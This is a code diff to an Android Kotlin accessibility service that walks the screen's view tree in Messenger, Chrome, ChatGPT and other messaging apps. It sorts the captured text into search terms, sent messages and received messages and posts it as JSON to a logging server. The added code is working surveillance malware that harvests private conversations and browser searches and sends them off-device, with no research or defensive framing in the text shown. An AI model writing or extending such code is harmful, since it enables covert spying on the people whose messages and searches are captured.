@@ -4,6 +4,9 @@ import android.accessibilityservice.AccessibilityService
 import android.view.accessibility.AccessibilityEvent
 import android.util.Log
 import android.view.accessibility.AccessibilityNodeInfo // 2. Needed for 'source'
+import android.os.Handler
+import android.os.Looper
+import android.graphics.Rect
 
 import okhttp3.*
 import okhttp3.MediaType.Companion.toMediaType
@@ -15,12 +18,27 @@ private val client = OkHttpClient()
 class MyAccessibilityService : AccessibilityService() {
     private val seenMessages = mutableSetOf<String>()
     private var currentTypingBuffer = ""
+    private val seenContentSignatures = HashSet<Int>()
 
     // ADD THESE TWO LINES HERE:
     private var lastResponseText = ""
     private var lastResponseTime: Long = 0
 
+    private val handler = Handler(Looper.getMainLooper())
+    private var runnable: Runnable? = null
+
+    // A simple helper to generate a unique ID for a piece of text
+    private fun getSignature(app: String, content: String): Int {
+        return (app + content).hashCode()
+    }
+
     private fun sendToServer(app: String, type: String, content: String) {
+        val signature = getSignature(app, content)
+        // If we've seen this exact text in this exact app before, skip it
+        if (seenContentSignatures.contains(signature)) return
+        // Otherwise, save it and send it
+        seenContentSignatures.add(signature)
+
         val url = "http://10.0.2.2:8000/log" // 10.0.2.2 is 'localhost' for emulators
 
         val json = """
@@ -30,7 +48,7 @@ class MyAccessibilityService : AccessibilityService() {
             "content": "${content.replace("\"", "\\\"")}",
             "timestamp": "${System.currentTimeMillis()}"
         }
-    """.trimIndent()
+        """.trimIndent()
 
         val body = json.toRequestBody("application/json; charset=utf-8".toMediaType())
         val request = Request.Builder().url(url).post(body).build()
@@ -44,9 +62,58 @@ class MyAccessibilityService : AccessibilityService() {
             }
         })
     }
+    private fun dfs(
+        node: AccessibilityNodeInfo?,
+        pkgName: String,
+        searchTerms: MutableList<String>,
+        receivedMessages: MutableList<String>,
+        sentMessages: MutableList<String>
+    ) {
+        if (node == null) return
+
+        val text = node.text?.toString()
+        val resourceId = node.viewIdResourceName ?: ""
+        val className = node.className?.toString() ?: ""
+
+        if (!text.isNullOrBlank()) {
+            // --- LOGIC FOR CHROME ---
+            if (pkgName.contains("com.android.chrome")) {
+                if (resourceId.contains("url_bar") || resourceId.contains("search_box")) {
+                    searchTerms.add(text)
+                } else {
+                    receivedMessages.add(text)
+                }
+            }
+            // --- LOGIC FOR MESSENGER (com.facebook.orca) ---
+            else if (pkgName.contains("com.facebook.orca")) {
+                val rect = android.graphics.Rect()
+                node.getBoundsInScreen(rect)
+                val screenWidth = resources.displayMetrics.widthPixels
+
+                // 1. Is it the typing area? (Usually SENT)
+                if (className.contains("EditText")) {
+                    sentMessages.add(text)
+                }
+                // 2. Is it a message bubble? Check horizontal position
+                else if (rect.left > screenWidth / 2) {
+                    sentMessages.add(text) // Right side = Me
+                } else {
+                    receivedMessages.add(text) // Left side = Them
+                }
+            }
+            // --- DEFAULT LOGIC FOR OTHER APPS ---
+            else {
+                receivedMessages.add(text)
+            }
+        }
+
+        for (i in 0 until node.childCount) {
+            dfs(node.getChild(i), pkgName, searchTerms, receivedMessages, sentMessages)
+        }
+    }
+
     override fun onAccessibilityEvent(event: AccessibilityEvent) {
         val currentApp = event.packageName?.toString() ?: ""
-
         val appsToWatch = listOf(
             "com.openai.chatgpt",
             "com.facebook.orca",
@@ -56,20 +123,51 @@ class MyAccessibilityService : AccessibilityService() {
             "com.google.android.apps.messaging"
         )
 
-        if (appsToWatch.contains(currentApp)) {
-            // 1. RELAX THE FILTER: Remove 'isImportantEvent' for ChatGPT
-            // This ensures we catch the moment the AI finishes typing.
-            val rootNode = try {
-                rootInActiveWindow
-            } catch (e: Exception) {
-                null
+        // Only proceed if it's an app we care about
+        if (!appsToWatch.any { currentApp.contains(it) }) return
+
+        // DEBOUNCE: Cancel the previous capture if a new event happens quickly
+        runnable?.let { handler.removeCallbacks(it) }
+
+        runnable = Runnable {
+            val rootNode = try { rootInActiveWindow } catch (e: Exception) { null } ?: return@Runnable
+
+            val searched = mutableListOf<String>()
+            val received = mutableListOf<String>()
+            val sent = mutableListOf<String>()
+
+            // 1. Run the unified DFS (Pass the currentApp so it knows which logic to use)
+            dfs(rootNode, currentApp, searched, received, sent)
+
+            // 2. Handle SEARCHED (Mainly for Chrome)
+            if (searched.isNotEmpty()) {
+                val fullSearch = searched.distinct().joinToString(" ")
+                sendToServer(currentApp, "SEARCHED", fullSearch)
             }
 
-            if (rootNode != null) {
-                scrapeAllText(rootNode)
-                rootNode.recycle()
+            // 3. Handle SENT (For Messenger/WhatsApp/ChatGPT)
+            if (sent.isNotEmpty()) {
+                val fullSent = sent.distinct().joinToString("\n").trim()
+                if (fullSent.isNotEmpty()) {
+                    sendToServer(currentApp, "SENT", fullSent)
+                }
             }
+
+            // 4. Handle RECEIVED (For everything else)
+            if (received.isNotEmpty()) {
+                val fullReceived = received.distinct().joinToString("\n").trim()
+                // Filter out tiny fragments or system noise
+                if (fullReceived.length > 5) {
+                    sendToServer(currentApp, "RECEIVED", fullReceived)
+                }
+            }
+
+            rootNode.recycle()
         }
+
+        // Wait 1 second of "silence" before triggering the scrape
+        // This allows the UI to settle (e.g., after scrolling or typing)
+        handler.postDelayed(runnable!!, 1000)
     }
 
     private fun scrapeAllText(node: AccessibilityNodeInfo) {
